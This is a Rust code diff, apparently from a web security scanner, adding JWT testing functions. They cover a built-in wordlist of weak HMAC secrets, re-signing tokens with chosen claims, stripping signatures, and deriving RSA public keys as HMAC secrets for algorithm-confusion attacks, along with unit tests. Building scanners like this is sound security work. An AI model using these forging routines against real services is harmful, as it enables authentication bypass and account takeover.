@@ -269,12 +269,249 @@ pub fn tokens_in_request(req: &crate::util::HttpParts, raw: &[u8]) -> Vec<Jwt> {
 pub fn secrets() -> &'static [String] {
     static LIST: std::sync::OnceLock<Vec<String>> = std::sync::OnceLock::new();
     LIST.get_or_init(|| {
-        crate::paths::jwt_secrets()
+        let mut list: Vec<String> = crate::paths::jwt_secrets()
             .ok()
             .and_then(|p| {
                 crate::util::read_text_file_capped(&p, crate::util::MAX_TEXT_FILE_BYTES).ok()
             })
             .map(|t| t.lines().map(str::to_string).collect())
-            .unwrap_or_default()
+            .unwrap_or_default();
+        for s in BUILT_IN_SECRETS {
+            if !list.iter().any(|x| x == s) {
+                list.push((*s).to_string());
+            }
+        }
+        list
     })
+}
+
+/// Well-known HMAC secrets WebProbe always tries, on top of Burp's list
+/// when that is installed: framework and tutorial defaults and the
+/// commonest placeholder words. WebProbe's own list, not Burp's file.
+pub const BUILT_IN_SECRETS: &[&str] = &[
+    "secret",
+    "your-256-bit-secret",
+    "your-384-bit-secret",
+    "your-512-bit-secret",
+    "secretkey",
+    "secret_key",
+    "secret-key",
+    "mysecret",
+    "my_secret",
+    "my-secret",
+    "mysecretkey",
+    "supersecret",
+    "super_secret",
+    "topsecret",
+    "s3cr3t",
+    "jwt_secret",
+    "jwt-secret",
+    "jwtsecret",
+    "JWT_SECRET",
+    "jwtkey",
+    "changeme",
+    "change_me",
+    "changeit",
+    "password",
+    "passw0rd",
+    "123456",
+    "12345678",
+    "1234567890",
+    "admin",
+    "test",
+    "testing",
+    "default",
+    "key",
+    "private",
+    "shhhhh",
+    "keyboard cat",
+    "your_jwt_secret",
+    "your-secret-key",
+    "secret123",
+    "qwerty",
+];
+
+impl Jwt {
+    /// The payload as a JSON object, if it is one.
+    pub fn claims(&self) -> Option<serde_json::Map<String, serde_json::Value>> {
+        match serde_json::from_slice::<serde_json::Value>(&self.payload()).ok()? {
+            serde_json::Value::Object(m) => Some(m),
+            _ => None,
+        }
+    }
+
+    /// The "exp" claim, in seconds since the epoch.
+    pub fn exp(&self) -> Option<i64> {
+        let v = self.claims()?.get("exp")?.clone();
+        v.as_i64().or_else(|| v.as_f64().map(|f| f as i64))
+    }
+}
+
+/// The token re-signed with HMAC-SHA256 under `key`: alg set to HS256,
+/// `header` entries added or replaced, and the payload replaced by `claims`
+/// when given.
+pub fn hs256_with(
+    t: &Jwt,
+    header: &[(&str, serde_json::Value)],
+    claims: Option<&serde_json::Map<String, serde_json::Value>>,
+    key: &[u8],
+) -> String {
+    let mut h = t.header.clone();
+    h.insert("alg".into(), "HS256".into());
+    for (k, v) in header {
+        h.insert((*k).into(), v.clone());
+    }
+    let hb = B64.encode(serde_json::to_vec(&h).unwrap_or_default());
+    let pb = match claims {
+        Some(c) => B64.encode(serde_json::to_vec(c).unwrap_or_default()),
+        None => t.payload_b64.clone(),
+    };
+    let input = format!("{hb}.{pb}");
+    let sig = hmac::<sha2::Sha256>(key, input.as_bytes());
+    format!("{input}.{}", B64.encode(sig))
+}
+
+/// The token with its signature removed (`header.payload.`).
+pub fn without_signature(t: &Jwt) -> String {
+    format!("{}.{}.", t.header_b64, t.payload_b64)
+}
+
+fn der_len(n: usize) -> Vec<u8> {
+    if n < 0x80 {
+        vec![n as u8]
+    } else {
+        let bytes: Vec<u8> = n
+            .to_be_bytes()
+            .iter()
+            .copied()
+            .skip_while(|&b| b == 0)
+            .collect();
+        let mut v = vec![0x80 | bytes.len() as u8];
+        v.extend(bytes);
+        v
+    }
+}
+
+fn der(tag: u8, body: &[u8]) -> Vec<u8> {
+    let mut v = vec![tag];
+    v.extend(der_len(body.len()));
+    v.extend_from_slice(body);
+    v
+}
+
+fn der_uint(b: &[u8]) -> Vec<u8> {
+    let b: Vec<u8> = b.iter().copied().skip_while(|&x| x == 0).collect();
+    let mut body = Vec::with_capacity(b.len() + 1);
+    if b.first().is_none_or(|&x| x & 0x80 != 0) {
+        body.push(0);
+    }
+    body.extend(b);
+    der(0x02, &body)
+}
+
+/// The X.509 SubjectPublicKeyInfo DER of an RSA public key (what Java's
+/// `Key.getEncoded()` and Go's `MarshalPKIXPublicKey` return).
+pub fn rsa_spki_der(n: &[u8], e: &[u8]) -> Vec<u8> {
+    let rsa = der(0x30, &[der_uint(n), der_uint(e)].concat());
+    // rsaEncryption OID 1.2.840.113549.1.1.1, NULL parameters.
+    let alg = der(
+        0x30,
+        &[
+            &[
+                0x06, 0x09, 0x2a, 0x86, 0x48, 0x86, 0xf7, 0x0d, 0x01, 0x01, 0x01,
+            ][..],
+            &[0x05, 0x00],
+        ]
+        .concat(),
+    );
+    let mut bits = vec![0u8];
+    bits.extend(rsa);
+    der(0x30, &[alg, der(0x03, &bits)].concat())
+}
+
+/// The PEM text of a SubjectPublicKeyInfo DER, 64-column lines, ending in a
+/// newline.
+pub fn spki_pem(der: &[u8]) -> String {
+    let b = base64::engine::general_purpose::STANDARD.encode(der);
+    let mut out = String::from("-----BEGIN PUBLIC KEY-----\n");
+    for chunk in b.as_bytes().chunks(64) {
+        out.push_str(std::str::from_utf8(chunk).unwrap_or(""));
+        out.push('\n');
+    }
+    out.push_str("-----END PUBLIC KEY-----\n");
+    out
+}
+
+/// The RSA public keys (n, e) of a JWK or a JWK Set.
+pub fn rsa_keys_in(v: &serde_json::Value) -> Vec<(Vec<u8>, Vec<u8>)> {
+    let one = |k: &serde_json::Value| -> Option<(Vec<u8>, Vec<u8>)> {
+        if k.get("kty")?.as_str()? != "RSA" {
+            return None;
+        }
+        Some((b64d(k.get("n")?.as_str()?)?, b64d(k.get("e")?.as_str()?)?))
+    };
+    match v.get("keys").and_then(|k| k.as_array()) {
+        Some(keys) => keys.iter().filter_map(one).collect(),
+        None => one(v).into_iter().collect(),
+    }
+}
+
+/// The HMAC secrets a verifier confused into using an RSA public key as an
+/// HS256 key might hold: the PEM text with and without its final newline,
+/// and the DER.
+pub fn confusion_secrets(n: &[u8], e: &[u8]) -> Vec<Vec<u8>> {
+    let der = rsa_spki_der(n, e);
+    let pem = spki_pem(&der);
+    vec![
+        pem.clone().into_bytes(),
+        pem.trim_end().as_bytes().to_vec(),
+        der,
+    ]
+}
+
+#[cfg(test)]
+mod forge_tests {
+    use super::*;
+
+    const TOKEN: &str = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJleHAiOjE3OTcwNjcxOTIsInN1YiI6ImFsaWNlIn0.-Wnw9oSst3IP0oM3t19BrTQLOFeOyjLgYnl-mQq7YMw";
+
+    #[test]
+    fn exp_is_read_from_the_claims() {
+        assert_eq!(Jwt::parse(TOKEN).unwrap().exp(), Some(1797067192));
+    }
+
+    #[test]
+    fn a_re_signed_token_verifies_under_its_key() {
+        let t = Jwt::parse(TOKEN).unwrap();
+        let forged = Jwt::parse(&hs256_with(&t, &[("kid", "x".into())], None, b"k")).unwrap();
+        assert_eq!(forged.alg(), "HS256");
+        assert_eq!(forged.header["kid"], "x");
+        assert_eq!(weak_secret(&forged, ["nope", "k"]), Some("k".into()));
+        assert_eq!(forged.payload_b64, t.payload_b64);
+    }
+
+    #[test]
+    fn the_spki_of_webprobes_own_key_matches_its_private_key() {
+        // The SPKI built from (n, e) must hold the same modulus as the
+        // PKCS#1 private key ring loads.
+        let n = b64d(JWK_N).unwrap();
+        let spki = rsa_spki_der(&n, &[1, 0, 1]);
+        let der = base64::engine::general_purpose::STANDARD
+            .decode(JWK_KEY_DER_B64)
+            .unwrap();
+        let key = ring::signature::RsaKeyPair::from_der(&der).unwrap();
+        let public = key.public().as_ref().to_vec();
+        // ring's public key is the PKCS#1 RSAPublicKey; the SPKI wraps it in
+        // a BIT STRING after the algorithm identifier.
+        assert!(spki.ends_with(&public), "SPKI does not wrap the PKCS#1 key");
+        assert!(spki_pem(&spki).starts_with("-----BEGIN PUBLIC KEY-----\nMIIBIjAN"));
+    }
+
+    #[test]
+    fn keys_are_read_from_a_set_or_a_single_jwk() {
+        let one = serde_json::json!({"kty": "RSA", "n": "AQAB", "e": "AQAB"});
+        assert_eq!(rsa_keys_in(&one).len(), 1);
+        let set = serde_json::json!({"keys": [one, {"kty": "EC"}]});
+        assert_eq!(rsa_keys_in(&set).len(), 1);
+    }
 }
